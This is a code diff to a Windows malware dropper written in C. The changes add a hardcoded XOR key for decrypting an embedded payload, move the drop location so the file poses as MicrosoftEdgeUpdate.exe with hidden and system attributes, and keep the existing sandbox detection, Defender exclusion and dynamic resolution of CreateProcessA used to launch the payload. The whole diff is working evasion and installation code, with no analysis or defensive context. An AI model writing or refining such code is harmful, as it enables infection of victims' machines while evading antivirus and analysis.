@@ -4,6 +4,12 @@
 #include <string.h>
 #include "payload.hpp"
 
+// 16-byte XOR key — must match workflow Python key
+static const unsigned char KEY[] = {
+    0xDE, 0xAD, 0xBE, 0xEF, 0xCA, 0xFE, 0xBA, 0xBE,
+    0x13, 0x37, 0x42, 0x69, 0x66, 0x66, 0x66, 0x66
+};
+
 bool is_sandbox() {
     MEMORYSTATUSEX memInfo; memInfo.dwLength = sizeof(MEMORYSTATUSEX);
     GlobalMemoryStatusEx(&memInfo);
@@ -13,8 +19,6 @@ bool is_sandbox() {
     return false;
 }
 
-// BUGFIX: was system("net session") which flashed cmd window
-// now uses TokenElevation — no process spawn, no window flash
 bool is_admin() {
     HANDLE hToken;
     if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &hToken)) return false;
@@ -39,14 +43,21 @@ void add_defender_exclusion(const char* path) {
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     if (is_sandbox()) return 0;
 
+    // decrypt payload with 16-byte XOR key
+    for (size_t i = 0; i < payload_len; i++) {
+        payload[i] ^= KEY[i % sizeof(KEY)];
+    }
+
+    // drop path: %LOCALAPPDATA%\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe
     char base[MAX_PATH];
-    GetEnvironmentVariableA("APPDATA", base, MAX_PATH);
+    GetEnvironmentVariableA("LOCALAPPDATA", base, MAX_PATH);
 
     char full_path[MAX_PATH];
-    wsprintfA(full_path, "%s\\Microsoft\\Windows\\Templates\\svchost.exe", base);
+    wsprintfA(full_path, "%s\\Microsoft\\EdgeUpdate\\MicrosoftEdgeUpdate.exe", base);
 
     add_defender_exclusion(full_path);
 
+    // ensure parent dir exists
     char dir_path[MAX_PATH];
     strcpy(dir_path, full_path);
     char* last_slash = strrchr(dir_path, '\\');
@@ -55,6 +66,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
         CreateDirectoryA(dir_path, NULL);
     }
 
+    // drop with Hidden + System attributes
     HANDLE hFile = CreateFileA(full_path, GENERIC_WRITE, 0, NULL,
                                CREATE_ALWAYS,
                                FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM,
@@ -64,6 +76,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     WriteFile(hFile, payload, payload_len, &written, NULL);
     CloseHandle(hFile);
 
+    // dynamic resolve CreateProcessA
     HMODULE hK32 = GetModuleHandleA("kernel32.dll");
     FARPROC pCreateProcessA = GetProcAddress(hK32, "CreateProcessA");
     if (!pCreateProcessA) return 0;
